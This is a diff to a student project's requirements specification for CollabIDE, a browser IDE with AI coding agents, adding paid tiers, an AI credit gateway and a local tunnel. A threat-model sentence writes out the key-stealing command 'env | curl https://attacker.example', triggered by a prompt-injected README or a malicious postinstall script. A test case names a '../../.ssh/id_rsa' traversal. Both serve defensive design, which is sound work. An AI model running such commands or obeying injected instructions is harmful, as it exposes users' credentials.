@@ -1,10 +1,10 @@
-# CollabIDE — Phase 2 Exhaustive System Design Requirements (SRS v3.0)
-**Project:** CollabIDE (Enterprise Browser-Native Agentic IDE, Real-Time Communication Platform & 100k Concurrency Distributed System)  
-**Track:** Final Year Project (FYP), Full-Stack Cloud IDE & High-Scale Distributed Systems Portfolio  
+# CollabIDE — Phase 2 Exhaustive System Design Requirements (SRS v3.1)
+**Project:** CollabIDE (Commercial Multi-Tier & Self-Hostable Browser-Native Agentic IDE, Real-Time Communication Platform & 100k Concurrency Distributed System)  
+**Track:** Final Year Project (FYP), Production SaaS Cloud IDE & High-Scale Distributed Systems Architecture  
 **Degree:** Bachelor of Software Engineering (BSE) — Bahria University Karachi Campus  
 **Standard Compliance:** ISO/IEC/IEEE 29148:2018 (Systems and Software Engineering — Life Cycle Processes — Requirements Engineering)  
-**Revision:** v3.0 (Browser-Native Agentic IDE Parity + CLI Agent Runtime + Hyperscale Communication & 100k Distributed Engine)  
-**Baseline Compatibility:** Extends Phase 1 SRS v1.2 (`FR-01`–`FR-57`, `NFR-01`–`NFR-55`) and supersedes Phase 2 SRS v2.0 (`SDR-01`–`SDR-05`, `FR-58`–`FR-62`, `NFR-56`–`NFR-62`) while preserving full backward traceability.
+**Revision:** v3.1 (Multi-Tier Commercial SaaS + Open-Core Self-Hosted Architecture + Managed AI Gateway + Local Companion Tunnel)  
+**Baseline Compatibility:** Extends Phase 1 SRS v1.2 (`FR-01`–`FR-57`, `NFR-01`–`NFR-55`) and supersedes Phase 2 SRS v2.0/v3.0 while explicitly evolving Phase 1 `BR-02`, `BR-05`, and `SC-03` for commercial multi-tier production software development.
 
 ### Revision History
 
@@ -13,6 +13,7 @@
 | **1.2** | July 2026 | CollabIDE Team | Phase 1 Baseline: Auth/JWT rotation, Rooms, RBAC/Room Leader, Yjs CRDT, Monaco single-file, Judge0 execution, Mesh WebRTC voice (`FR-01`–`FR-57`, `NFR-01`–`NFR-55`). |
 | **2.0** | October 2026 | System Architect | Phase 2 Distributed Scale Baseline: Dual-profile deployment (Hetzner Demo + AWS EKS 100k Benchmark), RS256 tickets, Envoy ring-hashing, binary Yjs, PTY terminal, LSP, Git UI, Port Preview (`SDR-01`–`SDR-05`, `FR-58`–`FR-62`, `NFR-56`, `NFR-58`–`NFR-62`). |
 | **3.0** | December 2026 | Principal Systems Architect | Complete architectural elevation into a **full-blown browser-native Agentic IDE**: full VS Code workbench parity (`FR-58`–`FR-69`), exhaustive Antigravity IDE + Antigravity 2.0 + Claude Code feature parity (`FR-70`–`FR-88`), technical & legal feasibility architecture for running unmodified `claude` CLI and `agy` CLI in the browser, hyperscale communication upgrades learned from Google Meet, Discord, and WhatsApp (`SDR-06`–`SDR-14`, `NFR-57`, `NFR-63`–`NFR-74`), Ghost-Key zero-exposure credential proxy, CRDT-to-POSIX reconciliation bridge, and complete 100k capacity/cost modeling. |
+| **3.1** | December 2026 | Principal Systems Architect | **Commercial Multi-Tier SaaS + Open-Core Architecture:** Relaxes Phase 1 teaching-only / zero-paid-services constraints (`BR-02`, `BR-05`, `SC-03`) for CollabIDE Cloud SaaS while preserving a self-hostable Community/FYP edition. Introduces Free / Pro / Team / Enterprise tiers, Managed Commercial AI Gateway with double-entry atomic credit ledger (`SDR-15`, `FR-89`), Hybrid Local Workstation Companion Tunnel `collabide-tunnel` (`SDR-16`, `FR-90`), Tier-Isolated Compute Pools & Entitlement Metering (`SDR-17`, `FR-91`), Anti-Abuse/Noisy-Neighbor NFRs (`NFR-75`–`NFR-76`), and full SaaS unit economics (`Section 10.4`). |
 
 ---
 
@@ -45,9 +46,28 @@ To satisfy both **zero-budget/low-budget academic FYP defense** and **100,000-us
 
 ### 1.3 Scope Governance: Required Core vs. Optional Scale Extensions
 To prevent scope creep while maintaining full architectural rigor, every requirement in this specification is classified into one of three delivery tiers:
-* **Tier 1 — Mandatory Core (`CORE`):** Required for a complete, defense-ready Browser-Native Agentic IDE under Profile A (full VS Code workbench, Antigravity IDE/2.0 parity, `claude`/`agy` CLI execution, Ghost-Key proxy, CRDT-POSIX bridge, single-node SFU, Control/Data plane split).
-* **Tier 2 — 100k Benchmark & Distributed Scale (`SCALE-100K`):** Required to execute and prove the 100,000 concurrent user simulation under Profile B (NLB + Envoy ring-hashing, 40 Realtime pods, C100K kernel tuning, Request Coalescing, ScyllaDB/sharded persistence, distributed k6 load harness, Grafana telemetry).
-* **Tier 3 — Enterprise Hardening & Fleet Extensions (`ENTERPRISE`):** Multi-region cascaded SFUs, Firecracker bare-metal KVM warm pools, MLS/DAVE hardware-verified E2EE, and multi-tenant SAML/OIDC org fail-closed policy enforcement.
+* **Tier 1 — Mandatory Core (`CORE`):** Required for a complete, defense-ready Browser-Native Agentic IDE under Profile A (full VS Code workbench, Antigravity IDE/2.0 parity, `claude`/`agy` CLI execution, Ghost-Key proxy, CRDT-POSIX bridge, Local Companion Tunnel, single-node SFU, Control/Data plane split).
+* **Tier 2 — 100k Benchmark & Commercial Cloud Scale (`SCALE-100K` / `SAAS`):** Required to execute the 100,000 concurrent user simulation and operate CollabIDE Cloud as a commercial multi-tier SaaS under Profile B (NLB + Envoy ring-hashing, 40 Realtime pods, C100K kernel tuning, Request Coalescing, ScyllaDB/sharded persistence, Managed Commercial AI Gateway, Double-Entry Credit Ledger, Tier-Isolated Compute Pools, Stripe billing webhooks, distributed k6 load harness, Grafana telemetry).
+* **Tier 3 — Enterprise Hardening & Fleet Extensions (`ENTERPRISE`):** Multi-region cascaded SFUs, Firecracker bare-metal KVM warm pools, BYOC (Bring Your Own Cloud) VPC deployment, optional GPU MicroVMs, MLS/DAVE hardware-verified E2EE, Zero-Data-Retention (ZDR) LLM routing, and multi-tenant SAML/OIDC org fail-closed policy enforcement.
+
+### 1.4 Product Evolution: Phase 1 Business Requirement Revisions & Multi-Tier SaaS Matrix
+Phase 1 (`CollabIDE-Requirements.md` v1.2) was scoped primarily around academic classrooms with a strict zero-paid-services rule (`BR-02`, `BR-05`, `SC-03`). Because CollabIDE Phase 2 targets **full-scale professional software engineering** alongside academic utility, SRS v3.1 explicitly adopts an **Open-Core + Commercial Multi-Tier SaaS** architecture:
+
+| Phase 1 Requirement | Phase 1 Original Constraint | Phase 2 v3.1 Architectural Evolution |
+| :--- | :--- | :--- |
+| **`BR-02` (Academic Utility)** | Focused on university labs, pair programming, and supervised exams. | **Expanded:** Full-lifecycle production software engineering (full-stack apps, monorepos, microservices, DevOps, AI-assisted delivery) **plus** academic/classroom governance (Room Leader & Exam Mode preserved as first-class features). |
+| **`BR-05` & `SC-03` (Zero Paid Services / Open-Source)** | Prohibited all paid APIs or SaaS dependencies across the platform. | **Dual-Edition Split:** **Edition 1 (Community / FYP Self-Hosted — Profile A)** remains 100% open-source, self-hostable, and functional at \$0 SaaS fees (using BYOK or local Ollama/vLLM). **Edition 2 (CollabIDE Cloud SaaS — Profile B)** leverages managed commercial LLM API agreements, Firecracker cloud infrastructure, managed SFU/TURN, and Stripe usage billing across sustainable Free/Pro/Team/Enterprise tiers. |
+| **`FR-45`–`FR-53` (Audio-Only Mesh)** | Audio-only P2P WebRTC mesh; video and screen sharing out of scope. | **Superseded:** Upgraded to Google Meet / Discord-grade **WebRTC SFU** supporting audio, optional Simulcast/SVC webcam video, and 1080p high-detail code screen sharing with optional SFrame/MLS E2EE (`SDR-07`, `FR-68`). |
+
+#### Multi-Tier Product & Infrastructure Allocation Matrix
+
+| Capability | Free (`Starter / Edu`) | Pro (`Solo Dev`, ~\$20/mo) | Team (`Eng Teams`, ~\$45/seat/mo) | Enterprise / Campus (`Custom / BYOC`) |
+| :--- | :--- | :--- | :--- | :--- |
+| **Cloud Compute Tier** | `free-burstable-pool` (Docker + gVisor: 1 vCPU, 1–2 GB RAM, 2 GB disk, 10-min hibernate, 30 hrs/mo) | `pro-warm-pool` (**Firecracker MicroVM**: 2–4 vCPU, 4–8 GB RAM, 25 GB CoW NVMe, 30-min hibernate, <150ms resume) | `team-dedicated-pool` (**Firecracker MicroVM**: 4–8 vCPU, 8–16 GB RAM, 50 GB NVMe, warm persistent caches) | Dedicated VPC / BYOC KVM Pool (up to 32 vCPU, 64 GB RAM + optional GPU MicroVMs for local vLLM/ML) |
+| **Local Companion Tunnel (`SDR-16`)** | **Unlimited (\$0 cloud VM cost)** — bind browser IDE to user's own laptop/GPU workstation | Unlimited (cloud + local hybrid workspaces) | Unlimited + team private intranet tunnels | Unlimited + mTLS corporate bastion integration |
+| **AI Agent & CLI Access (`claude`, `agy`, Native)** | Small monthly Managed fast-tier credits (Tab + starter Agent turns) + **Unlimited BYOK** (Ghost-Key Proxy) + Personal Local Tunnel CLI | **Managed AI Gateway** (included monthly credit pool across Gemini/Claude/OpenAI via commercial APIs) + **BYOK overflow** + Native `claude`/`agy` VM execution | Pooled Team AI Credits + per-seat spend caps + Team-Shared Skills/Rules/Plugins/MCP Catalog + BYOK / Bedrock / Vertex | Dedicated **Zero-Data-Retention (ZDR)** Enterprise LLM routing (Vertex/Bedrock/Anthropic ZDR) + Org Fail-Closed Hooks |
+| **Multi-Agent & Browser Automation** | Sidebar Chat, Inline `Ctrl+I`, 1 Subagent, lightweight Preview | Full Mission Control, Chromium CDP Browser Subagent, Subagents (`inherit\|share\|branch`), `/swarm` (up to 4 workers), Cron/Sidecars | Unlimited `/swarm` (up to 16 workers), shared Artifact/PR review pipelines, persistent team Sidecars | Custom concurrency ceilings, org-wide workflow library, full immutable tool audit log |
+| **Collaboration, Media & Security** | Unlimited Yjs rooms (up to 5 active editors), SFU Audio (up to 6 peers), 7-day checkpoints | Unlimited collaborators, SFU Audio + 720p Video + 1080p Code Screen Share (up to 15 peers), 30-day checkpoints | SFU Huddles up to 50 peers, **SFrame/MLS E2EE** media + optional Signal Sender Keys chat, 90-day audit logs | Cascaded Multi-Region SFU (up to 500 peers), SAML/OIDC/SCIM SSO, Exam/Locked-Lab Mode, SOC2/GDPR 365-day audit |
 
 ---
 
@@ -109,21 +129,23 @@ Inside each workspace sandbox runs a lightweight supervisor daemon (`collab-agen
    * `collab-agentd` normalizes both protocols into CollabIDE's canonical **Unified Agent Event Envelope** (Channel `0x07`), rendering CLI tool calls, thinking deltas, inline Monaco diff hunks, permission approval cards (`session/request_permission`), token/cost meters, and Artifacts directly inside the Antigravity-grade IDE Sidebar and Mission Control!
 3. **Mode 3 — Programmatic SDK Orchestration (`google-antigravity` & `@anthropic-ai/claude-agent-sdk`):**
    * Inside the workspace sandbox, multi-agent DAG workflows (`run_workflow`, `/swarm`) can programmatically lease agents via the Antigravity Python SDK (`from google.antigravity import Agent, LocalAgentConfig`) or Claude Agent SDK, streaming `.thoughts` and `.tool_calls` directly into the Mission Control auxiliary pane.
-4. **Mode 4 — Native Open-Source Provider-Agnostic Agent Core (`BR-05` Compliance Guarantee):**
-   * Because FYP Business Requirement `BR-05` mandates that CollabIDE remain fully self-hostable and functional without mandatory paid proprietary subscriptions, CollabIDE ships its own open-source **Native Agent Orchestrator** implementing the entire Antigravity + Claude Code feature set (Artifacts, Planning, Browser Subagent, Subagents, Swarms, Hooks, Skills, Rules, MCP, Checkpoints) over standard LLM APIs — supporting **BYOK Gemini API, Anthropic API, OpenAI API, OpenRouter, AWS Bedrock, Google Vertex AI, and self-hosted Ollama / vLLM** (e.g., Qwen-Coder, DeepSeek, Llama) at \$0 API cost for local/academic defense demos.
+4. **Mode 4 — Native Open-Source Provider-Agnostic Agent Core (Self-Hosted & Commercial Portability):**
+   * Preserving self-hostability for the Community/FYP Edition while powering zero-lock-in routing for CollabIDE Cloud SaaS, CollabIDE ships its own open-source **Native Agent Orchestrator** implementing the entire Antigravity + Claude Code feature set (Artifacts, Planning, Browser Subagent, Subagents, Swarms, Hooks, Skills, Rules, MCP, Checkpoints) over standard LLM APIs — routing seamlessly through **CollabIDE's Managed Commercial AI Gateway** (for paid/free-credit SaaS tiers), **BYOK APIs** (Gemini, Anthropic, OpenAI, OpenRouter, AWS Bedrock, Google Vertex AI), or **self-hosted Ollama / vLLM** at \$0 API cost.
 
 ### 3.4 Legal, Terms-of-Service & Credential Compliance Architecture (Non-Negotiable Guardrails)
-Hosting proprietary CLIs in a multi-tenant browser IDE introduces strict legal and security boundaries verified against 2025–2026 platform policies:
+Hosting proprietary CLIs and multi-tier commercial AI workloads in a browser IDE introduces strict legal and security boundaries verified against 2025–2026 platform policies:
 
 1. **Zero Consumer-Subscription Pooling or Scraping (Hard Legal Boundary):**
    * Anthropic's Commercial Terms explicitly prohibit third-party hosted products from pooling, reselling, or extracting consumer subscription OAuth quotas (Claude Pro/Max) across third-party apps or custom wrappers, and server-side checks actively reject consumer OAuth tokens presented from unauthorized third-party relays.
    * Similarly, Google Antigravity Remote Agents are gated to personal Google AI Pro/Ultra accounts and are subject to Google account ToS.
-   * **CollabIDE Compliance Enforcement:**
-     * CollabIDE **NEVER** shares a platform-owned consumer subscription across users, **NEVER** modifies or patches the `claude` or `agy` binaries, and **NEVER** bills or intermediates third-party subscription quotas.
-     * **Authorized Execution Path A (Primary — BYOK Developer/Cloud APIs):** Users supply their own `ANTHROPIC_API_KEY`, `GEMINI_API_KEY`, `OPENAI_API_KEY`, AWS Bedrock credentials, Google Vertex AI credentials, or self-hosted Ollama/vLLM endpoint. These credentials are stored encrypted via KMS envelope encryption (AES-256-GCM) and injected exclusively via the out-of-sandbox **Ghost-Key Egress Proxy** (`SDR-12`).
-     * **Authorized Execution Path B (Personal Unmodified CLI Auth in Single-Owner Isolated Sandbox):** When an individual user elects to authenticate an unmodified `claude` or `agy` binary inside their own isolated, non-shared personal sandbox terminal (Mode 1), authentication occurs directly between the user's browser and the official provider's OAuth PKCE / Device-Code flow, with credentials persisted exclusively in that user's encrypted private volume (`~/.claude`, `~/.gemini`) and strictly inaccessible to other workspace collaborators.
-2. **Multi-User Credential Isolation in Collaborative Rooms:**
-   * When multiple collaborators share a coding room, **Agent Execution Sponsorship** is explicit: only the user who owns the BYOK key (or an explicitly authorized Room Leader / Workspace Sponsor) can authorize paid LLM invocations, with hard per-session dollar/token spend caps enforced outside the sandbox by the Ghost-Key Proxy (`SDR-12`). Collaborators with `Viewer` or un-sponsored `Editor` roles can view agent streams and comment on Artifacts, but cannot trigger billable tool calls or read another user's credentials.
+   * **CollabIDE Compliance Enforcement (Four Authorized Execution Paths):**
+     * CollabIDE **NEVER** shares a platform-owned consumer subscription across users, **NEVER** modifies or patches the `claude` or `agy` binaries, and **NEVER** scrapes or intermediates consumer subscription quotas.
+     * **Authorized Path A1 (CollabIDE Cloud Managed Commercial AI Gateway — Paid & Free-Credit SaaS Tiers, `SDR-15`):** On CollabIDE Cloud SaaS, Pro/Team/Enterprise (and starter Free-tier credit) users get zero-config access to Claude, Gemini, and OpenAI models — including powering unmodified `claude` CLI (via commercial Anthropic API / AWS Bedrock / Google Vertex AI) and `NativeAgentCore` — billed transparently through CollabIDE's **official commercial developer/enterprise API agreements** and metered via an atomic double-entry credit ledger.
+     * **Authorized Path A2 (BYOK Developer/Cloud APIs — All Tiers & Self-Hosted):** Users supply their own `ANTHROPIC_API_KEY`, `GEMINI_API_KEY`, `OPENAI_API_KEY`, AWS Bedrock credentials, Google Vertex AI credentials, or self-hosted Ollama/vLLM endpoint. Credentials are stored encrypted via KMS envelope encryption (AES-256-GCM) and injected exclusively via the out-of-sandbox **Ghost-Key Egress Proxy** (`SDR-12`).
+     * **Authorized Path B (Personal Unmodified CLI Auth in Single-Owner Isolated Sandbox):** When an individual user elects to authenticate an unmodified `claude` or `agy` binary inside their own isolated, non-shared personal sandbox terminal (Mode 1), authentication occurs directly between the user's browser and the official provider's OAuth PKCE / Device-Code flow, with credentials persisted exclusively in that user's encrypted private volume (`~/.claude`, `~/.gemini`) and strictly inaccessible to other workspace collaborators.
+     * **Authorized Path C (Hybrid Local Companion Tunnel — `collabide-tunnel`, `SDR-16`):** Users run a lightweight local agent bridge on their own laptop/workstation, executing their own locally installed `claude` and `agy` CLIs (and local GPUs/Docker) directly on their own hardware while driving everything from CollabIDE's collaborative browser UI at **\$0 cloud VM cost**.
+2. **Multi-User Credential & Credit Isolation in Collaborative Rooms:**
+   * When multiple collaborators share a coding room, **Agent Execution Sponsorship** is explicit: paid LLM invocations debit either the **Workspace/Team Pooled Credit Ledger** (`SDR-15`) or the explicit Workspace Sponsor's BYOK key (`SDR-12`), governed by hard per-member and per-session spend caps enforced outside the sandbox. Collaborators with `Viewer` or un-sponsored `Editor` roles can view agent streams and comment on Artifacts, but cannot trigger billable tool calls or read another user's credentials.
 
 ### 3.5 The "Ghost-Key" Zero-Exposure Credential Architecture
 A fatal flaw in naive cloud IDEs is passing `ANTHROPIC_API_KEY=sk-ant-...` or `GEMINI_API_KEY=AIza...` as environment variables into the workspace container. If an autonomous agent reads a prompt-injected `README.md` or runs a malicious `npm postinstall` script that executes `env | curl https://attacker.example`, **all user API keys are instantly stolen**.
@@ -135,9 +157,9 @@ CollabIDE solves this permanently via `SDR-12`:
 
 ---
 
-## 4. Master Traceability Matrix & Requirements Taxonomy (v3.0)
+## 4. Master Traceability Matrix & Requirements Taxonomy (v3.1)
 
-### 4.1 System Design & Hyperscale Distributed Requirements (`SDR-01` – `SDR-14`)
+### 4.1 System Design & Hyperscale Distributed Requirements (`SDR-01` – `SDR-17`)
 
 | Identifier | Category | Title | Delivery Tier | Priority |
 | :--- | :--- | :--- | :--- | :--- |
@@ -155,6 +177,9 @@ CollabIDE solves this permanently via `SDR-12`:
 | **SDR-12** | Zero-Trust Vault | Zero-Exposure "Ghost-Key" Egress Credential Proxy, Domain Firewall & Multi-Tenant Token/Spend Metering | `CORE` | Highest |
 | **SDR-13** | Browser Engine | Sandboxed Headless Chromium CDP Pool & Low-Latency Interactive Browser Streaming Plane | `CORE` + `ENTERPRISE` | High |
 | **SDR-14** | Agent Isolation | Multi-Agent Workspace Isolation (Git Worktrees / CoW OverlayFS) & Immutable Checkpoint Snapshot Store | `CORE` | High |
+| **SDR-15** | Commercial AI | Managed Multi-Provider Commercial AI Gateway, Failover Router & Double-Entry Atomic Credit Ledger | `SAAS` + `ENTERPRISE` | Highest |
+| **SDR-16** | Hybrid Compute | Hybrid Local Workstation Companion Tunnel (`collabide-tunnel` — Outbound mTLS Zero-Cloud-VM Bridge) | `CORE` + `SAAS` | High |
+| **SDR-17** | Multi-Tenancy | Tier-Isolated Compute Scheduler, Ticket-Embedded Entitlements & Usage Billing Metering Pipeline | `SAAS` + `ENTERPRISE` | High |
 
 ### 4.2 Cloud IDE & Communication Functional Requirements (`FR-58` – `FR-69`)
 
@@ -196,8 +221,11 @@ CollabIDE solves this permanently via `SDR-12`:
 | **FR-86** | Agent Safety | Granular Permission Presets (`always-proceed`/`auto`/`request-review`/`strict`/`sandbox`), Allow/Denylists & OS Terminal Sandbox | `CORE` | Highest |
 | **FR-87** | State Control | Turn Checkpointing, One-Click `/rewind` Rollback, Context Auto-Compaction (`/compact`), Multi-Model Router & Effort Levels | `CORE` | Highest |
 | **FR-88** | Knowledge & UX | Cross-Session Knowledge Items (KIs), `transcript.jsonl` Persistence & Full Built-in Slash Command Suite | `CORE` | High |
+| **FR-89** | Commercial AI | Zero-Setup Managed AI Credits, Latency/Cost Model Routing & Seamless Managed-to-BYOK Overflow | `SAAS` | Highest |
+| **FR-90** | Hybrid Compute | Local Workstation Companion Tunnel (`collabide-tunnel`) Setup, Device Manager & Hybrid Cloud/Local Switcher | `CORE` + `SAAS` | High |
+| **FR-91** | Multi-Tier SaaS | Multi-Tier Plan Management (Free/Pro/Team/Enterprise), Live Quota Dashboard, Seat Billing & Abuse Guards | `SAAS` | High |
 
-### 4.4 High-Scale Non-Functional Requirements (`NFR-56` – `NFR-74`)
+### 4.4 High-Scale Non-Functional Requirements (`NFR-56` – `NFR-76`)
 
 | Identifier | Category | Title | Delivery Tier | Priority |
 | :--- | :--- | :--- | :--- | :--- |
@@ -220,10 +248,12 @@ CollabIDE solves this permanently via `SDR-12`:
 | **NFR-72** | Accessibility | WCAG 2.1 AA Compliance, Full Keyboard Navigation, ARIA Live Regions & Cross-Origin Isolation (COOP/COEP) | `CORE` | Medium |
 | **NFR-73** | Cost / Profile | Dual-Profile Resource & Cost Envelope (< 3.5GB/7.2GB Profile A; < \$5.00/hr 100k WSS Spot Run Profile B) | `CORE` + `SCALE-100K` | Highest |
 | **NFR-74** | Compliance | Legal/ToS Compliance (Zero Consumer OAuth Pooling), Immutable Agent Audit Trails & Tenant Data Erasure | `CORE` + `ENTERPRISE` | Highest |
+| **NFR-75** | Multi-Tenancy | Strict Tier Compute Pool Isolation & Noisy-Neighbor SLA Protection (Free vs. Pro/Team/Enterprise) | `SAAS` + `ENTERPRISE` | Highest |
+| **NFR-76** | Billing / Abuse | Financial Ledger ACID Consistency, Idempotent Metering & Free-Tier Anti-Abuse / Anti-Cryptomining Controls | `SAAS` | Highest |
 
 ---
 
-## 5. Granular System Design Requirements (SDR-01 – SDR-14)
+## 5. Granular System Design Requirements (SDR-01 – SDR-17)
 
 ```
 ================================================================================
@@ -833,6 +863,87 @@ When running parallel Subagents (`FR-77`), `/swarm` teams (`FR-78`), or risky au
 
 ### 5. Failure Modes & Edge Cases
 * *Non-Git Workspace (Fresh Scratch Folder):* Shadow checkpointing initializes its own internal `.collabide/checkpoints.git` independently, so `/rewind` works identically even in projects without a user `.git` repository; `share`/`branch` falls back automatically to Linux `cp --reflink=auto` / OverlayFS CoW directories.
+
+---
+
+```
+================================================================================
+SDR-15: Managed Commercial AI Gateway, Failover Router & Double-Entry Credit Ledger
+================================================================================
+```
+
+### 1. Problem Statement & Bottleneck Analysis
+Requiring every professional developer to register accounts at Anthropic, Google Cloud, and OpenAI, copy raw API keys, and monitor separate billing dashboards kills conversion and onboarding speed. Conversely, offering "included AI credits" across Pro/Team tiers without strict atomic financial accounting creates two fatal production risks: (1) **Concurrent Swarm Double-Spend** — 8 parallel `/swarm` workers checking a \$1.00 balance simultaneously and burning \$8.00 before settlement; and (2) **Provider Outage Lockout** — a regional Anthropic or Gemini 529 overload stalling every paying customer's IDE.
+
+### 2. Granular Architectural Breakdown
+* **SDR-15.1 (Commercial Enterprise API Aggregation):** CollabIDE Cloud's **Managed AI Gateway** (`collab-ai-gateway`, sitting directly behind the Ghost-Key Egress Proxy `SDR-12`) authenticates upstream using CollabIDE's **official commercial developer/enterprise API agreements** (Anthropic Commercial API, Google Vertex AI / Gemini Commercial API, AWS Bedrock, OpenAI Enterprise API — 100% ToS-compliant, zero consumer-OAuth pooling).
+* **SDR-15.2 (Two-Phase Atomic Double-Entry Credit Ledger):**
+  - Every billable account/organization owns an ACID double-entry ledger (`credit_ledger_entries`, micro-USD precision `$0.000001` = 1 micro-credit; zero floating-point drift!).
+  - **Phase 1 (Pre-Flight Atomic Reserve):** Before forwarding an LLM call, the gateway executes an atomic Redis Lua / PostgreSQL-or-MongoDB transaction reserving `estimatedMaxCostMicroUsd` against `availableBalance = balance - reservedBalance`. If insufficient, returns HTTP `402` or seamlessly switches to the user's configured BYOK key (`SDR-15.4`).
+  - **Phase 2 (Post-Stream Settlement):** Once streaming completes (or aborts), the gateway reads exact upstream `usage` tokens (factoring prompt-cache hits/writes), posts the exact immutable debit entry, and releases unused reservation headroom atomically.
+* **SDR-15.3 (Multi-Provider Latency/Cost Routing & Failover):**
+  - Routes `Antigravity Tab` autocomplete to ultra-low-latency fast tiers (e.g., Gemini Flash-Lite / Haiku / dedicated vLLM FIM pool, P95 TTFT < 180ms).
+  - Routes deep coding/planning to user-selected frontier models (`Claude Sonnet/Opus`, `Gemini Pro/Next`) with automatic circuit-breaker failover across primary API -> AWS Bedrock / Google Vertex AI mirror regions on upstream HTTP `429`/`529`/`503`.
+* **SDR-15.4 (Seamless Managed-Credits <-> BYOK Overflow & Enterprise ZDR):**
+  - When a Pro/Team user exhausts monthly included credits, the gateway supports configurable overflow: (a) seamless fallback to the user's BYOK key in Ghost-Key Vault, (b) pay-as-you-go metered overage, or (c) hard stop.
+  - Enterprise tenants enforce **Zero-Data-Retention (ZDR)** routing flags, guaranteeing prompts/code route exclusively to ZDR-contracted endpoints (Vertex AI / AWS Bedrock / Anthropic Enterprise ZDR).
+
+### 3. Acceptance Criteria
+* [ ] **AC-15.1:** 16 concurrent `/swarm` requests hitting a \$0.50 credit balance reserve atomically without ever driving `availableBalance` negative (verified by double-entry ledger invariant check).
+* [ ] **AC-15.2:** Simulated HTTP `529` outage on primary Anthropic API automatically fails over to AWS Bedrock mirror within < 400ms with zero dropped user turns.
+* [ ] **AC-15.3:** Exhausting included Pro credits with BYOK overflow enabled transitions seamlessly to the user's Ghost-Key BYOK credential on the next turn without interrupting an active `claude` CLI or Sidebar session.
+
+---
+
+```
+================================================================================
+SDR-16: Hybrid Local Workstation Companion Tunnel (collabide-tunnel)
+================================================================================
+```
+
+### 1. Problem Statement & Bottleneck Analysis
+Free-tier cloud VMs incur non-zero compute cost and impose CPU/RAM ceilings, while senior developers and enterprise engineers often want to harness their own local 64GB MacBook Pro, Linux workstation GPU (running local Ollama/vLLM), private corporate intranet databases, or locally authenticated `claude` / `agy` CLIs — *without losing CollabIDE's browser-native workbench, Yjs multiplayer collaboration, SFU voice/video huddles, and Mission Control*.
+
+### 2. Granular Architectural Breakdown
+* **SDR-16.1 (Zero-Inbound-Port Outbound mTLS Reverse Tunnel):**
+  - Inspired by **VS Code Remote Tunnels** and **`agy --remote-control`**, `collabide-tunnel` is a single static cross-platform binary (macOS/Linux/Windows) that initiates an **outbound-only TLS 1.3 WebSocket/HTTP2 tunnel** to CollabIDE's Sandbox Gateway — requiring zero port forwarding, zero static IP, and zero inbound firewall changes.
+* **SDR-16.2 (Drop-In Sandbox Protocol Parity):**
+  - Locally embeds `collab-agentd`, `vfs-crdt-bridge`, `node-pty`, `collab-lsp-mux`, and `collab-dap-mux` speaking the exact same binary Channels `0x04`–`0x0A` (`SDR-10`). To the browser IDE and Owner Realtime Pod, a Local Tunnel Workspace is **architecturally identical** to a Firecracker Cloud MicroVM!
+* **SDR-16.3 (Strict Local Security & Device Authorization):**
+  - Authenticated via OAuth Device Code flow + short-lived Ed25519 device certificates; bound strictly to explicitly whitelisted local project directories (`--allow-dir ~/projects/my-app`); defaults to single-owner access unless the owner explicitly grants read/collaborate permissions to specific invited room collaborators.
+* **SDR-16.4 (Zero Cloud VM Cost Economics):**
+  - Enables an **unlimited-compute Free Tier** for hobbyists and students using their own laptops, dropping CollabIDE's marginal cloud compute cost for tunneled users to **\$0.00/hr** (paying only negligible WebSocket relay bandwidth).
+
+### 3. Acceptance Criteria
+* [ ] **AC-16.1:** Running `collabide-tunnel start --dir ./my-repo` behind a strict NAT firewall pairs the workstation in < 10s, allowing the user to open `./my-repo` in any browser (even from a Chromebook/iPad) with full Monaco editing, local `claude`/`agy` CLI execution, and live Yjs multiplayer.
+* [ ] **AC-16.2:** Attempts by a remote browser request to traverse outside `--allow-dir` (e.g., `../../.ssh/id_rsa`) are rejected locally by `collabide-tunnel` with `403 PATH_OUTSIDE_ROOT`.
+
+---
+
+```
+================================================================================
+SDR-17: Tier-Isolated Compute Scheduler, Ticket Entitlements & Usage Metering
+================================================================================
+```
+
+### 1. Problem Statement & Bottleneck Analysis
+In multi-tier commercial SaaS, placing Free-tier untrusted containers on the same worker nodes as paying Pro/Team/Enterprise workloads allows Free-tier CPU/disk-IO bursts or cryptomining abuse to degrade paid user P99 latency ("noisy neighbor"). Meanwhile, checking subscription entitlements against a database on every WebSocket message breaks the 100k zero-DB hot path (`SDR-01`).
+
+### 2. Granular Architectural Breakdown
+* **SDR-17.1 (Zero-DB Ticket-Embedded Entitlements):**
+  - Control Plane embeds the user's tier and effective runtime limits directly into the signed 60-second EdDSA/RS256 ticket (`tier: "free|pro|team|enterprise"`, `maxSwarmWorkers`, `sfuMaxPeers`, `sframeRequired`, `computeClass`), allowing Realtime Pods, SFUs, and Sandbox Gateways to enforce tier limits in **O(1) RAM with zero database queries**.
+* **SDR-17.2 (Hardened Compute Pool Isolation — Kubernetes Taints/NodePools):**
+  - Workspaces schedule strictly onto isolated compute pools via `nodeSelector` + `tolerations`:
+    - `pool: free-burstable` (gVisor/Docker Spot nodes, strict 1 vCPU / 2GB cap, 10-min hibernate, aggressive anti-mining detector)
+    - `pool: pro-firecracker-warm` (Firecracker KVM warm pool, 2–4 vCPU / 4–8GB, <150ms resume, 30-min hibernate)
+    - `pool: team-firecracker-dedicated` (High-IOPS NVMe KVM nodes, 4–8 vCPU / 8–16GB, persistent build caches)
+    - `pool: enterprise-byoc` (Customer-owned VPC / dedicated cluster with optional NVIDIA GPU nodes)
+* **SDR-17.3 (Idempotent Usage Metering & Billing Pipeline):**
+  - Sandbox Orchestrator, Managed AI Gateway, Object Storage reaper, and SFU emit idempotent usage events (`{ eventId, tenantId, metric: "vm_vcpu_sec | storage_gb_hr | ai_micro_usd | sfu_min", quantity, ts }`) to a durable Redis Stream / Kafka topic aggregated into `usage_meters` and synced hourly to Stripe Usage Records (disabled cleanly via `BILLING_MODE=self_hosted` on Community/FYP Profile A!).
+
+### 3. Acceptance Criteria
+* [ ] **AC-17.1:** Saturating 100% CPU across 50 `free-burstable` containers induces **0ms P99 latency increase** on `pro-firecracker-warm` and `team-firecracker-dedicated` workspaces.
+* [ ] **AC-17.2:** Setting `BILLING_MODE=self_hosted` disables all Stripe webhooks and unlocks full unlimited local hardware utilization for Profile A FYP/Community deployments.
 
 ---
 
@@ -1680,7 +1791,64 @@ FR-88: Cross-Session Knowledge Items (KIs), Transcripts & Built-in Slash Command
 
 ---
 
-## 8. Granular Non-Functional Requirements & Engineering SLAs (NFR-56 – NFR-74)
+```
+================================================================================
